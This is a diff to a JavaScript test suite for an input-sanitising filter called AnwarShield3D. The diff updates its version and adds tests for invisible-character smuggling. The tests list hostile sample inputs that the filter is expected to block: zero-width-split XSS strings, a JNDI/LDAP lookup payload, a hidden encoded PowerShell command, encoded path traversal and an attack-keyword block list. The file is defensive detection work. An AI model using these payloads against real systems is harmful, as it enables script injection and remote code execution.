@@ -20,13 +20,13 @@ const semanticFamilies = sandbox.__ANWAR_SEMANTIC_TEST_FIXTURES__;
 assert.ok(Array.isArray(semanticFamilies), 'Semantic phrase fixtures must be available only in this isolated test sandbox.');
 const shield=sandbox.AnwarShield3D;
 
-test('version',()=>assert.equal(shield.version,'0.11.0'));
+test('version',()=>assert.equal(shield.version,'0.12.0'));
 
 test('upgrades a previously loaded 0.9.0 shield instance',()=>{
  const legacySandbox={...sandbox,AnwarShield3D:{version:'0.9.0'}};
  legacySandbox.globalThis=legacySandbox;
  vm.runInNewContext(source,legacySandbox,{filename:'anwar-shield-3d.js'});
- assert.equal(legacySandbox.AnwarShield3D.version,'0.11.0');
+ assert.equal(legacySandbox.AnwarShield3D.version,'0.12.0');
 });
 test('blocks isolated attack vocabulary',()=>{
  for(const value of ['XSS','xss','SQL Injection','RCE','CSRF','SSRF','XXE','SSTI','LFI','RFI','Path Traversal','Prototype Pollution','Phishing','Reverse Shell','LDAP Injection','NoSQL Injection','Command Injection']){
@@ -80,6 +80,40 @@ test('blocks ClickFix and FileFix paste lures plus hidden Unicode tag smuggling'
  const tag=String.fromCodePoint(0xE006D);
  assert.equal(shield.inspect('https://exa'+tag+'mple.com').status,'blocked');
  assert.equal(shield.inspect('https://example.com/article').status,'clean');
+});
+test('blocks visually blank invisible-only payloads and preserves ordinary whitespace and writing',()=>{
+ const hiddenOnly=[
+  '\u200B',
+  '\u200B\u2060\uFEFF',
+  '\u202E\u2066\u2069',
+  '\u00AD\u034F\uFE0F',
+  ' \u200B \t',
+  String.fromCodePoint(0xE006D)
+ ];
+ for(const value of hiddenOnly){
+  const result=shield.inspect(value);
+  assert.equal(result.status,'blocked',JSON.stringify(value));
+ }
+ for(const value of [
+  '',
+  '   ',
+  '\n\t  ',
+  'هذه ملاحظة عربية عادية.',
+  'می\u200Cخواهم شعر بنویسم.',
+  '👩‍💻 تكتب ملاحظة سليمة.'
+ ]){
+  assert.equal(shield.inspect(value).status,'clean',JSON.stringify(value));
+ }
+});
+test('detects executable indicators concealed by zero-width and direction-control characters',()=>{
+ for(const value of [
+  'java\u200Bscript:alert(1)',
+  '<scr\u200Bipt>alert(1)</scr\u200Bipt>',
+  '$\u2060{jndi:ldap://example.invalid/a}',
+  'powershell\u202E -NoProfile -WindowStyle Hidden -EncodedCommand SGVsbG8='
+ ]){
+  assert.equal(shield.inspect(value).status,'blocked',JSON.stringify(value));
+ }
 });
 test('blocks encoded and obfuscated XSS and traversal variants',()=>{
  for(const value of ['%3Cscript%3Ealert(1)%3C/script%3E','%253Cscript%253Ealert(1)%253C/script%253E','&#x3c;script&#x3e;alert(1)','\\x3cscript\\x3ealert(1)','%252e%252e%252fsecret.txt']){
